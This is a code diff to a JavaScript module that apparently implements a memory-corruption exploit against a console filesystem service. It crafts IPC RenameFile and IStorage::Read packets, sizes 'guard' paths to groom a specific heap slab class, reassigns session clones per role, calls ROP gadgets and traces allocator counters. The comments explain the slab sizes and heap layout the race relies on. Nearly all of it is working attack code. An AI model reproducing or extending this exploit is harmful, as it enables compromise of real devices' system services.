@@ -1,8 +1,12 @@
 import coreRuntime from "../runtime.mjs";
+import {validateGuardPlan} from "../config.mjs";
+import {isVerboseLogging, verboseLog} from "../logger.mjs";
+import {formatOpenFootprint} from "../log-format.mjs";
 
 const {
     F_Tick,
     GADGET_MEMCPY,
+    GADGET_MEMSET,
     allocPage,
     allocWorkerResources,
     applyCmifContext,
@@ -19,18 +23,21 @@ const {
     getMountHandle,
     hex32,
     ipcCommit,
+    ipcCommitChecked,
     ipcCreateDirectory,
     ipcCreateFile,
     ipcFreeSpace,
     ipcGetEntryType,
+    ipcDeleteDirectoryRecursivelyChecked,
     normalizedPath,
     openContentStorage,
     openFspSession,
     prepPacket,
+    prepareIpcStorageReadPacket,
+    readAllocationCounters,
     removeScratchTree,
     sendIPC,
     write32,
-    write64,
     write8,
     writeStr,
     writeXDesc
@@ -74,6 +81,7 @@ export async function openFspSessions({helpers}) {
     const handles = {
         auxiliaryStorageHandle: 0,
         candidateHandle: 0,
+        drainStorages: [],
         extentTriggerHandle: 0,
         extraStorages: [],
         pinHandle: 0,
@@ -152,11 +160,15 @@ export async function createScratchTree({
     const segments = ["S0_" + segmentSalt, "S1_" + segmentSalt, "S2_" + segmentSalt];
     const markerPath = SCRATCH_DIR + "/" + segments[0] + "/" + segments[1] + "/" + segments[2] + "/SPAN_MARKER";
 
-    const scratchBefore = ipcGetEntryType(savedHandle, SCRATCH_DIR);
+    const scratchRecovery = recoverStaleScratchTree(savedHandle, SCRATCH_DIR);
 
-    if (scratchBefore.error !== 0x202) {
-        return failScratch(failedStep("scratch-path-must-be-absent",
-                                      "result=" + hex32(scratchBefore.error)));
+    if (!scratchRecovery.ok) {
+        return failScratch(failedStep(scratchRecovery.failureReason,
+                                      scratchRecovery.failureDetail));
+    }
+
+    if (scratchRecovery.removed) {
+        await log("Removed stale /hole from the previous run and verified the commit.");
     }
 
     const freeSpace = ipcFreeSpace(savedHandle, "/");
@@ -216,6 +228,53 @@ export async function createScratchTree({
     return {ok: true, SCRATCH_DIR, abortControlCanonical: abortControl.abortControlCanonical,
         canaryPath, dirtyFilePath, segments, selectedDir,
         setupPath: abortControl.setupPath, setupPkt: abortControl.setupPkt};
+}
+
+/**
+ * Remove a stale scratch directory before an attempt, returning success only after
+ * the deletion is committed and a follow-up lookup confirms absence.
+ */
+export function recoverStaleScratchTree(savedHandle, scratchDir) {
+    const initial = ipcGetEntryType(savedHandle, scratchDir);
+
+    if (initial.error === 0x202) {
+        return {ok: true, removed: false};
+    }
+
+    if (initial.error !== 0) {
+        return {ok: false, removed: false, failureReason: "scratch-path-check-failed",
+            failureDetail: "result=" + hex32(initial.error)};
+    }
+
+    if (initial.type !== 0) {
+        return {ok: false, removed: false, failureReason: "scratch-path-is-not-a-directory",
+            failureDetail: "type=" + initial.type};
+    }
+
+    const deletion = ipcDeleteDirectoryRecursivelyChecked(savedHandle, scratchDir);
+
+    if (deletion.transport !== 0 || deletion.result !== 0) {
+        return {ok: false, removed: false, failureReason: "stale-scratch-delete-failed",
+            failureDetail: "transport=" + hex32(deletion.transport) +
+                "; result=" + hex32(deletion.result)};
+    }
+
+    const commit = ipcCommitChecked(savedHandle);
+
+    if (commit.transport !== 0 || commit.result !== 0) {
+        return {ok: false, removed: false, failureReason: "stale-scratch-commit-failed",
+            failureDetail: "transport=" + hex32(commit.transport) +
+                "; result=" + hex32(commit.result)};
+    }
+
+    const verification = ipcGetEntryType(savedHandle, scratchDir);
+
+    if (verification.error !== 0x202) {
+        return {ok: false, removed: false, failureReason: "stale-scratch-absence-unverified",
+            failureDetail: "result=" + hex32(verification.error)};
+    }
+
+    return {ok: true, removed: true};
 }
 
 /** Create /hole on the save and commit it, so the tree exists on the media before the dirty writes start. */
@@ -356,18 +415,38 @@ function commitScratchTree(savedHandle) {
 /**
  * S4: open the primary IStorage and its clones. Six save clones and four root
  * clones fill the worker slots, so the wave layout fixes the count.
+ *
+ * `extraSaveClones` adds one save clone per guard the dose borrows from a path slot. The path
+ * slots send on root clones, and a rename issued there acts on the wrong mount: the request is
+ * rejected before it reaches the save directory, which is what bench B measured.
  */
 export async function openStorageAndClones({
     helpers,
     handleResources,
     SCRATCH_DIR,
+    pktBuf,
     rootSession,
-    savedHandle
+    savedHandle,
+    extraSaveClones = 0
 }) {
     const saveClones = [];
     const rootClones = [];
 
+    /*
+     * Counter 3 steps by whole pages, so a content storage that needs a fresh 0x600 slab
+     * shows up here as a page-sized step. This is the first of the four opens, and the one
+     * the copy phase inherits its slab layout from. The counters cost two extra IPC calls,
+     * so the trace stays off outside a verbose run.
+     */
+    const traceOpen = isVerboseLogging();
+    const countersBefore = traceOpen ? readAllocationCounters(rootSession, pktBuf) : null;
     const storageHandle = openContentStorage(rootSession);
+    const countersAfter = traceOpen ? readAllocationCounters(rootSession, pktBuf) : null;
+
+    if (traceOpen) {
+        await verboseLog("OPEN: label=storage" + formatOpenFootprint(countersBefore, countersAfter));
+    }
+
     const cleanupHandles = () => helpers.cleanup({
         ...handleResources,
         storageHandle, saveClones, rootClones
@@ -379,7 +458,9 @@ export async function openStorageAndClones({
         return failedStep("primary-storage-open-failed");
     }
 
-    for (let i = 0; i < 6; i++) {
+    const saveCloneCount = 6 + Math.max(0, Number(extraSaveClones) | 0);
+
+    for (let i = 0; i < saveCloneCount; i++) {
         const handle = cloneFsSession(savedHandle);
 
         if (!handle) {
@@ -438,11 +519,9 @@ export async function openTriggerHandles({
  * the heap layout the alias depends on, so never sort them or batch them together.
  */
 export function allocatePacketBuffers({
-    config,
     SCRATCH_DIR,
     canaryPath
 }) {
-    const extentTotal = config.EXTENT_SIZE + 1;
     const triggerBuf = allocPage(0x2000);
     const fragmentBufs = [];
 
@@ -467,7 +546,7 @@ export function allocatePacketBuffers({
     writeStr(fillerBuf0, fillerSrc);
     writeStr(fillerBuf1, fillerDst);
 
-    return {ok: true, canaryBufMem, extentTotal, fillerBuf0, fillerBuf1,
+    return {ok: true, canaryBufMem, fillerBuf0, fillerBuf1,
         fillerDst, fillerSrc, fragmentBufs, guardBuf0, guardBuf1, guardPath,
         guardPathC, triggerBuf};
 }
@@ -489,6 +568,26 @@ export function buildIpcRequests({
 }) {
     const REQ = [];
 
+    /*
+     * The guard list is a config claim, so it is checked before a single packet is written:
+     * a guard outside the rename slots would lose its own packet, and a delay list of the
+     * wrong length would leave a guard with no sleep to wait on.
+     */
+    const guardPlan = validateGuardPlan({
+        guardRoles: config.GUARD_ROLES,
+        guardDelays: config.guardDelays,
+        workerRoles: config.workerRoles,
+        candidateReadInWave: config.CANDIDATE_READ_IN_WAVE,
+        candidateReadRole: config.CANDIDATE_READ_ROLE,
+        fragmentRoles: config.FRAGMENT_ROLES
+    });
+
+    if (!guardPlan.ok) {
+        return {ok: false, error: guardPlan.error};
+    }
+
+    const guardRoles = config.GUARD_ROLES;
+
     for (let i = 0; i < 13; i++) {
         REQ.push(allocPage(0x2000));
     }
@@ -498,15 +597,7 @@ export function buildIpcRequests({
 
     // W1's IStorage::Read receives WAVE_READ_SIZE bytes through this B descriptor.
     const bottleneckRecv = allocPage(config.WAVE_READ_SIZE + 0x2000);
-    prepPacket(REQ[1], (4 | (1 << 24)) >>> 0, 0x0C, []);
-    write32(REQ[1] + 8n, BigInt(config.WAVE_READ_SIZE));
-    write32(REQ[1] + 12n, BigInt(Number(bottleneckRecv & 0xFFFFFFFFn)));
-    write32(REQ[1] + 16n, BigInt(((1 | (Number((bottleneckRecv >> 36n) & 7n) << 2) |
-        (Number((bottleneckRecv >> 32n) & 15n) << 28)) >>> 0)));
-    write32(REQ[1] + 0x20n, 0x49434653n);
-    write32(REQ[1] + 0x28n, 0n);
-    write64(REQ[1] + 0x30n, 0n);
-    write64(REQ[1] + 0x38n, BigInt(config.WAVE_READ_SIZE));
+    prepareIpcStorageReadPacket(REQ[1], 0, config.WAVE_READ_SIZE, bottleneckRecv);
 
     // Roles 2-5: fragment cmd 1002
     for (let i = 0; i < 4; i++) {
@@ -519,12 +610,37 @@ export function buildIpcRequests({
     prepPacket(REQ[6], (4 | (1 << 16)) >>> 0, 8, [[16, 0x49434653], [24, 7]]);
     writeXDesc(REQ[6], 8, canaryBufMem, canaryPath.length + 1);
 
-    // Roles 7-8: filler RenameFile (cmd 5)
+    /*
+     * Rename slots. A guard carries two 0x300-byte paths, so the module allocates one class-42
+     * buffer per path and the role holds two 0x330 chunks for the length of its handler: that
+     * is the dose. A filler carries a short source and a 0x7F0 destination, which lands in
+     * class 0x800 and leaves the class-42 slab alone. GUARD_ROLES decides which slot gets
+     * which; the validation above already proved the list is inside these slots.
+     */
     for (let idx = 7; idx <= 8; idx++) {
+        if (guardRoles.indexOf(idx) >= 0) {
+            continue;
+        }
+
         prepPacket(REQ[idx], (4 | (2 << 16)) >>> 0, 8,
                    [[32, 0x49434653], [40, 5]]);
         writeXDesc(REQ[idx], 8, fillerBuf0, 16);
         writeXDesc(REQ[idx], 16, fillerBuf1, 0x7F0, 1);
+    }
+
+    /*
+     * The candidate-read slot keeps its filler packet unless the in-wave read is armed, in
+     * which case it carries an IStorage::Read on the candidate instead. Only the packet
+     * changes here: the response buffer is allocated now, before any wave, so the send only
+     * has to patch the handle and the array allocation happens at the read, inside the wave.
+     */
+    let candidateReadBuf = 0;
+
+    if (config.CANDIDATE_READ_IN_WAVE === true) {
+        candidateReadBuf = allocPage(0x1000);
+        call_rop(GADGET_MEMSET, candidateReadBuf, 0xA5n, BigInt(config.CANDIDATE_READ_BYTES));
+        prepareIpcStorageReadPacket(REQ[config.CANDIDATE_READ_ROLE], 0,
+                                    config.CANDIDATE_READ_BYTES, candidateReadBuf);
     }
 
     // Role 9 support packets: pin, clear, pre-release
@@ -544,22 +660,20 @@ export function buildIpcRequests({
     write32(REQ[9] + 20n, 0n);
     write32(REQ[9] + 28n, 0n);
 
-    // Roles 10-11: guard RenameFile (cmd 5)
-    prepPacket(REQ[10], (4 | (2 << 16)) >>> 0, 8,
-               [[32, 0x49434653], [40, 5]]);
-    writeXDesc(REQ[10], 8, guardBuf0, 0x301);
-    writeXDesc(REQ[10], 16, guardBuf1, 0x301, 1);
-    prepPacket(REQ[11], (4 | (2 << 16)) >>> 0, 8,
-               [[32, 0x49434653], [40, 5]]);
-    writeXDesc(REQ[11], 8, guardBuf0, 0x301);
-    writeXDesc(REQ[11], 16, guardBuf1, 0x301, 1);
+    // Guard RenameFile (cmd 5): every role in the dose, in list order.
+    for (const role of guardRoles) {
+        prepPacket(REQ[role], (4 | (2 << 16)) >>> 0, 8,
+                   [[32, 0x49434653], [40, 5]]);
+        writeXDesc(REQ[role], 8, guardBuf0, 0x301);
+        writeXDesc(REQ[role], 16, guardBuf1, 0x301, 1);
+    }
 
     // Role 12: trigger GetEntryType (cmd 7)
     prepPacket(REQ[12], (4 | (1 << 16)) >>> 0, 8,
                [[16, 0x49434653], [24, 7]]);
     writeXDesc(REQ[12], 8, triggerBuf, config.SLOT_SIZE);
 
-    return {ok: true, REQ, clearPkt, pinPkt, prePkt};
+    return {ok: true, REQ, candidateReadBuf, clearPkt, pinPkt, prePkt};
 }
 
 /**
@@ -575,6 +689,7 @@ export async function checkPathPair({
     fillerSrc,
     guardPath,
     guardPathC,
+    pktBuf,
     rootSession,
     savedHandle
 }) {
@@ -624,7 +739,15 @@ export async function checkPathPair({
     }
 
     // Auxiliary IStorage.
+    const traceAuxiliary = isVerboseLogging();
+    const auxiliaryBefore = traceAuxiliary ? readAllocationCounters(rootSession, pktBuf) : null;
     auxiliaryStorageHandle = openContentStorage(rootSession);
+    const auxiliaryAfter = traceAuxiliary ? readAllocationCounters(rootSession, pktBuf) : null;
+
+    if (traceAuxiliary) {
+        await verboseLog("OPEN: label=auxiliary" + formatOpenFootprint(auxiliaryBefore, auxiliaryAfter));
+    }
+
 
     if (!auxiliaryStorageHandle) {
         removeScratchTree(savedHandle, SCRATCH_DIR);
@@ -687,6 +810,22 @@ export async function prepareWaveInfrastructure({
         rootClones[2], rootClones[3], saveClones[1], saveClones[2],
         saveClones[3], 0, saveClones[4], saveClones[5], triggerHandle
     ];
+
+    /*
+     * A path slot lent to the dose sends its rename on a save clone instead of its root clone.
+     * The clones come after the six the wave already uses, in dose order, so the mapping is
+     * stable whatever the slot is.
+     */
+    let borrowClone = 6;
+
+    for (const role of config.GUARD_ROLES || []) {
+        if (role < 2 || role > 5) {
+            continue;
+        }
+
+        roleHandles[role] = saveClones[borrowClone] || 0;
+        borrowClone++;
+    }
 
     const gates = createGateBlock();
     const plans = helpers.buildPlans({config: config, REQ, clearPkt,
